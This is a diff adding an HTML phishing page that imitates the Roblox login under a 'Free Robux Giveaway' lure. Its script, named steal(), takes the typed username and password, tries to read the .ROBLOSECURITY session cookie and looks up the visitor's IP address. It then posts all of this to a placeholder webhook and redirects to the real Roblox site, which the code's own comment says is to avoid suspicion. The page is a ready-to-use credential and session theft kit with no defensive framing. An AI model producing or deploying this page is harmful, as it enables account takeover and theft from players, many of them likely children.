@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Roblox - Login</title>
+  <link rel="stylesheet" href="https://www.roblox.com/css/leanbase.css">
+  <link rel="stylesheet" href="https://www.roblox.com/css/page.css">
+  <style>
+    body { background: #e3e3e3; }
+    .login-box { width: 400px; margin: 100px auto; background: white; padding: 30px; border-radius: 8px; }
+  </style>
+</head>
+<body>
+<div class="login-box">
+  <h2>Roblox Login</h2>
+  <p>Free Robux Giveaway - Login to claim!</p>
+  <input type="text" id="username" placeholder="Username" class="form-control"><br><br>
+  <input type="password" id="password" placeholder="Password" class="form-control"><br><br>
+  <button onclick="steal()">Login & Claim Robux</button>
+</div>
+
+<script>
+async function steal() {
+  const username = document.getElementById('username').value;
+  const password = document.getElementById('password').value;
+  
+  // Grab .ROBLOSECURITY cookie
+  const cookies = document.cookie;
+  let roblosecurity = cookies.split(';').find(c => c.trim().startsWith('.ROBLOSECURITY=')) || 'not found';
+  roblosecurity = roblosecurity.split('=')[1] || 'none';
+
+  const data = {
+    username: username,
+    password: password,
+    cookie: roblosecurity,
+    useragent: navigator.userAgent,
+    ip: await (await fetch('https://api.ipify.org')).text()
+  };
+
+  // Send to your webhook/logging server
+  fetch('https://your-webhook-or-server.com/log', {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify(data)
+  });
+
+  // Redirect to real Roblox to avoid suspicion
+  setTimeout(() => {
+    window.location = 'https://www.roblox.com/login';
+  }, 800);
+}
+</script>
+</body>
+</html>
